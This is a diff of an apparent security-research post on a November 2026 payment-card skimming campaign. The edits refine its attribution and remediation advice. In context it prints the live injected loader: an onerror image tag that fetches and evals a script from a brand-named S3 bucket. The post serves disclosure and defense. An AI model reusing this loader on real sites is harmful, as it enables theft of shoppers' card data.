@@ -12,7 +12,7 @@ TocOpen: true
 ---
 ## Summary
 
-We call this campaign **BrandStatic**, after its most consistent fingerprint: every victim gets its own Amazon S3 bucket named `<brand>-static`.
+We call this campaign **BrandStatic**, after its most consistent fingerprint: the loader is served from Amazon S3 buckets named after a target brand, `<brand>-static`. The mapping isn't one bucket per site. Sites reached through a shared vendor load that route's bucket: all 11 sites behind the compromised pixel loaded `lascanas-static`.
 
 On 27 November 2026 InfoHawk reported a card skimmer that ran on five retail checkouts the week before Black Friday: Lascana, Samsonite, American Tourister, Revolve and FWRD. It sends stolen data over a WebRTC data channel rather than an ordinary web request. The affected sites removed it on 24 and 25 November.
 
@@ -87,7 +87,7 @@ Two of the direct injections are the same trick in different places. On the rest
 "content": "<img src=x style='display:none' onerror=\"localStorage.x='var s=document.createElement(\\'script\\');s.src=\\'https://<brand>-static.s3.amazonaws.com/gtage.js\\';document.head.appendChild(s);window.__qa_<brand>=1;';eval(localStorage.x)\">"
 ```
 
-The single-page app rendered that field as HTML. On the subscription service, the same tag sat in the translated text of a form label. Neither site's JavaScript files changed. Whoever did this had write access to a content or configuration field: an admin account, an API key, or a vendor's back office. They didn't exploit a bug in the site's code. The victims run different stacks (IIS/ASP.NET, a React app on S3 and CloudFront, Magento behind Cloudflare, nginx), so a shared server vulnerability is unlikely. Stolen admin and vendor credentials are the more likely common thread.
+The single-page app rendered that field as HTML. On the subscription service, the same tag sat in the translated text of a form label. Neither site's JavaScript files changed. Whoever did this could write to a content or configuration field. From outside we can't tell how. An admin or integration account, an API key, a vendor's back office, or an application bug such as broken access control or injection in whatever stores that field would all leave the same trace. The victims run different stacks (IIS/ASP.NET, a React app on S3 and CloudFront, Magento behind Cloudflare, nginx), so one server vulnerability shared by all of them is unlikely. Compromised accounts are a plausible common thread, but initial access is unconfirmed until the site owners' audit logs show which account or process wrote the field.
 
 ## The payload
 
@@ -125,7 +125,7 @@ SHA-256   ac234b0b1b6ceb6da6270b228685af4ec16a98d118a972b15402ca9e6fb99213  (mod
 1. **Search your rendered HTML, not only your source code.** Search the HTML for `onerror=` and `-static.s3.amazonaws.com`, including text that comes from a CMS, translation files, a tag manager, consent-banner settings, and your vendors' configuration APIs.
 2. **Check your vendors' change windows.** If you run the Quorum pixel, treat 22–24 November as an exposure window and review it with your payment provider.
 3. **Allowlist `connect-src` on payment pages.** It blocks this kit's bootstrap. Add `script-src` without `'unsafe-inline'` to stop inline `onerror` handlers.
-4. **Rotate admin and vendor credentials.** Do this for every account that can edit page content, labels or tag configuration, not only code-deploy credentials, and turn on MFA for them.
+4. **Find out who wrote the field, then rotate.** Check the audit log or history of the content store for the account or process that last changed the affected text. Rotate credentials and turn on MFA for every account that can edit page content, labels or tag configuration, not only code-deploy credentials. If no account explains the change, look for an application flaw in the component that stores that content.
 5. **Test the way the attacker targets.** Use a phone-sized, touch-enabled browser on the actual payment step. Desktop scans of the home page miss this kit.
 
 ## Credit and disclosure
